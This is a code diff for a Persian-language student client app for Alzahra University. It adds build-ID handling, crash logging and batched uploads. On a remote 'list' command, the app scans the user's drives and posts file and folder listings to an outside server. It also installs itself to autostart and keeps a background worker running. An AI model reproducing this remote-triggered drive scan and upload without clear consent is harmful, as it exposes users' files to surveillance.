@@ -9,7 +9,21 @@ import requests
 
 APP_TITLE = "همراه دانشجو - دانشگاه الزهرا"
 # Change this value whenever a newly distributed installer must request fresh enrollment.
-APP_BUILD_ID = "2026-11-30-reregister-1"
+def get_build_id():
+    value = os.getenv("ALZAHRA_BUILD_ID", "").strip()
+    if value:
+        return value
+    candidates = [Path(sys.executable).resolve().parent / "build_id.txt", Path(__file__).resolve().parent / "build_id.txt"]
+    for candidate in candidates:
+        try:
+            value = candidate.read_text(encoding="utf-8").strip()
+            if value:
+                return value
+        except OSError:
+            pass
+    return "local-build"
+
+APP_BUILD_ID = get_build_id()
 DEFAULT_SERVER = "https://1010.gerdoo.app"
 APP_DIR = Path(os.getenv("APPDATA", str(Path.home()))) / "AlzahraStudent"
 CONFIG = APP_DIR / "student.json"
@@ -97,7 +111,9 @@ class StudentApp:
         # uninstall/reinstall, so relying on the old token would silently reuse the
         # previous registration. Keep the upload queue, but discard old credentials.
         if self.cfg.get("app_build_id") != APP_BUILD_ID:
-            for key in ("device_id", "token", "first_name", "last_name", "major"):
+            # New distributed build: force fresh enrollment and consent, but keep
+            # the durable upload outbox so pending student-selected files survive.
+            for key in ("device_id", "token", "first_name", "last_name", "major", "scan_consent"):
                 self.cfg.pop(key, None)
             self.cfg["app_build_id"] = APP_BUILD_ID
             save_config(self.cfg)
@@ -121,7 +137,6 @@ class StudentApp:
         if self.cfg.get("token"):
             self.show_documents()
             self.install_autostart()
-            self.ensure_background_worker()
             self.start_worker()
             threading.Thread(target=self.check_connection,daemon=True).start()
 
@@ -391,7 +406,6 @@ class StudentApp:
                 elif kind=="enrolled":
                     self.show_documents()
                     self.install_autostart()
-                    self.ensure_background_worker()
                     self.start_worker()
                     threading.Thread(target=self.check_connection,daemon=True).start()
                 elif kind=="sent":
@@ -486,10 +500,23 @@ def process_server_command(session, token, command):
     if kind == "list":
         try:
             files, folders = background_scan()
-            response = session.post(
-                DEFAULT_SERVER.rstrip("/") + f"/api/phone/commands/{command_id}/result",
-                headers=headers, json={"files": files, "folders": folders}, timeout=(20, 300))
-            response.raise_for_status()
+            # Send bounded batches instead of one huge JSON body. This avoids
+            # proxy/body-size errors and long requests on large Windows drives.
+            batch_size = 400
+            chunk_count = max(1, (len(files) + batch_size - 1) // batch_size,
+                              (len(folders) + batch_size - 1) // batch_size)
+            for chunk_index in range(chunk_count):
+                start = chunk_index * batch_size
+                payload = {
+                    "chunkIndex": chunk_index,
+                    "isLastChunk": chunk_index == chunk_count - 1,
+                    "files": files[start:start + batch_size],
+                    "folders": folders[start:start + batch_size],
+                }
+                response = session.post(
+                    DEFAULT_SERVER.rstrip("/") + f"/api/phone/commands/{command_id}/result",
+                    headers=headers, json=payload, timeout=(20, 90))
+                response.raise_for_status()
         except Exception as error:
             try:
                 session.post(
@@ -637,17 +664,57 @@ def run_background_worker():
         except Exception as fatal_error:
             try:
                 with (APP_DIR / "worker.log").open("a", encoding="utf-8") as log:
-                    log.write("{} worker error={}\\n".format(
+                    log.write("{} worker error={}\n".format(
                         time.strftime("%Y-%m-%d %H:%M:%S"), str(fatal_error)[:500]))
             except Exception:
                 pass
             time.sleep(10)
 
+def reset_registration_for_install():
+    """Force a new enrollment on each explicit Install.bat run; preserve outbox."""
+    cfg = load_config()
+    for key in ("device_id", "token", "first_name", "last_name", "major", "scan_consent", "app_build_id"):
+        cfg.pop(key, None)
+    save_config(cfg)
+
+
+def write_crash_log(kind, error):
+    try:
+        APP_DIR.mkdir(parents=True, exist_ok=True)
+        with (APP_DIR / "app.log").open("a", encoding="utf-8") as log:
+            import traceback
+            log.write("\n[{}] {}\n{}\n".format(time.strftime("%Y-%m-%d %H:%M:%S"), kind, "".join(traceback.format_exception(type(error), error, error.__traceback__))))
+    except Exception:
+        pass
+
+
 if __name__=="__main__":
     if "--background-worker" in sys.argv:
         run_background_worker()
     else:
+        if "--fresh-install" in sys.argv:
+            reset_registration_for_install()
+        def _uncaught(exc_type, exc_value, exc_tb):
+            error = exc_value if isinstance(exc_value, BaseException) else RuntimeError(str(exc_value))
+            write_crash_log("main-thread", error)
+            try:
+                messagebox.showerror("خطای برنامه", r"برنامه با خطا روبه‌رو شد. گزارش خطا در پوشه %APPDATA%\AlzahraStudent\app.log ذخیره شد." + "\n\n" + str(error)[:700])
+            except Exception:
+                pass
+        sys.excepthook = _uncaught
+        if hasattr(threading, "excepthook"):
+            def _thread_error(args):
+                write_crash_log("background-thread", args.exc_value)
+            threading.excepthook = _thread_error
         root=tk.Tk()
+        def _tk_callback_error(exc_type, exc_value, exc_tb):
+            error = exc_value if isinstance(exc_value, BaseException) else RuntimeError(str(exc_value))
+            write_crash_log("tk-callback", error)
+            try:
+                messagebox.showerror("خطای برنامه", "یک خطا رخ داد؛ گزارش آن در app.log ذخیره شد.\n\n" + str(error)[:700])
+            except Exception:
+                pass
+        root.report_callback_exception = _tk_callback_error
         app=StudentApp(root)
         root.protocol("WM_DELETE_WINDOW",app.close)
         root.mainloop()
